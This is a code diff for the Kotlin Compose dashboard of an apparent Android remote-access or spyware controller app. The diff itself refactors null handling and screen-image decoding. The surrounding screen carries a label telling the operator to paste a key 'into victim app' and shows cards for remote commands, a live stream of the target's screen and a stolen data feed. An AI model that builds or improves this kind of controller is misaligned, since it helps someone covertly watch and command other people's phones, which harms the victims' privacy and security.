@@ -3,6 +3,7 @@ package com.fixo.control
 import android.content.ClipData
 import android.content.ClipboardManager
 import android.content.Context
+import androidx.compose.foundation.Image
 import androidx.compose.foundation.background
 import androidx.compose.foundation.clickable
 import androidx.compose.foundation.layout.*
@@ -16,6 +17,8 @@ import androidx.compose.ui.Modifier
 import androidx.compose.ui.draw.clip
 import androidx.compose.ui.graphics.Brush
 import androidx.compose.ui.graphics.Color
+import androidx.compose.ui.graphics.asImageBitmap
+import androidx.compose.ui.layout.ContentScale
 import androidx.compose.ui.platform.LocalContext
 import androidx.compose.ui.text.font.FontFamily
 import androidx.compose.ui.text.font.FontWeight
@@ -77,7 +80,6 @@ fun DashboardScreen(
             .verticalScroll(rememberScrollState())
             .padding(18.dp)
     ) {
-        // header
         Row(verticalAlignment = Alignment.CenterVertically) {
             ShieldLogo(Modifier.size(42.dp))
             Spacer(Modifier.width(12.dp))
@@ -99,7 +101,6 @@ fun DashboardScreen(
 
         Spacer(Modifier.height(16.dp))
 
-        // key
         GlassCard(Modifier.fillMaxWidth()) {
             CardLabel("Your Key — paste into victim app")
             Row(verticalAlignment = Alignment.CenterVertically) {
@@ -124,16 +125,16 @@ fun DashboardScreen(
 
         Spacer(Modifier.height(12.dp))
 
-        // device
         GlassCard(Modifier.fillMaxWidth()) {
             CardLabel("Device")
-            if (device != null) {
+            val d = device
+            if (d != null) {
                 Row(verticalAlignment = Alignment.CenterVertically) {
                     Dot(online)
                     Spacer(Modifier.width(10.dp))
                     Column {
-                        Text(device!!.model, color = Color.White, fontSize = 14.sp, fontWeight = FontWeight.Bold)
-                        Text("Android ${device!!.android} • ${if (online) "online" else "offline"}",
+                        Text(d.model, color = Color.White, fontSize = 14.sp, fontWeight = FontWeight.Bold)
+                        Text("Android ${d.android} • ${if (online) "online" else "offline"}",
                             color = Color(0x80FFFFFF), fontSize = 11.sp)
                     }
                 }
@@ -144,7 +145,6 @@ fun DashboardScreen(
 
         Spacer(Modifier.height(12.dp))
 
-        // commands
         GlassCard(Modifier.fillMaxWidth()) {
             CardLabel("Commands")
             val cmds = listOf(
@@ -178,7 +178,6 @@ fun DashboardScreen(
 
         Spacer(Modifier.height(12.dp))
 
-        // live screen
         GlassCard(Modifier.fillMaxWidth()) {
             CardLabel("Live Screen")
             Box(
@@ -188,8 +187,9 @@ fun DashboardScreen(
                     .background(Color.Black),
                 contentAlignment = Alignment.Center
             ) {
-                if (screenB64 != null) {
-                    ScreenImage(screenB64!!)
+                val b64 = screenB64
+                if (b64 != null) {
+                    ScreenImage(b64)
                 } else {
                     Text("No stream active", color = Color(0x55FFFFFF), fontSize = 12.sp, letterSpacing = 3.sp)
                 }
@@ -212,7 +212,6 @@ fun DashboardScreen(
 
         Spacer(Modifier.height(12.dp))
 
-        // data
         GlassCard(Modifier.fillMaxWidth()) {
             CardLabel("Data Feed")
             Text(dataText, color = Color(0xFFFFB3C1), fontSize = 11.sp,
@@ -246,13 +245,18 @@ private fun CmdTile(label: String, modifier: Modifier = Modifier, onClick: () ->
 
 @Composable
 fun ScreenImage(b64: String) {
-    androidx.compose.foundation.Image(
-        bitmap = remember(b64) {
+    val bmp = remember(b64) {
+        try {
             val bytes = android.util.Base64.decode(b64, android.util.Base64.DEFAULT)
-            android.graphics.BitmapFactory.decodeByteArray(bytes, 0, bytes.size).asImageBitmap()
-        },
-        contentDescription = "screen",
-        modifier = Modifier.fillMaxSize(),
-        contentScale = androidx.compose.ui.layout.ContentScale.Fit
-    )
+            android.graphics.BitmapFactory.decodeByteArray(bytes, 0, bytes.size)?.asImageBitmap()
+        } catch (e: Exception) { null }
+    }
+    if (bmp != null) {
+        Image(
+            bitmap = bmp,
+            contentDescription = "screen",
+            modifier = Modifier.fillMaxSize(),
+            contentScale = ContentScale.Fit
+        )
+    }
 }
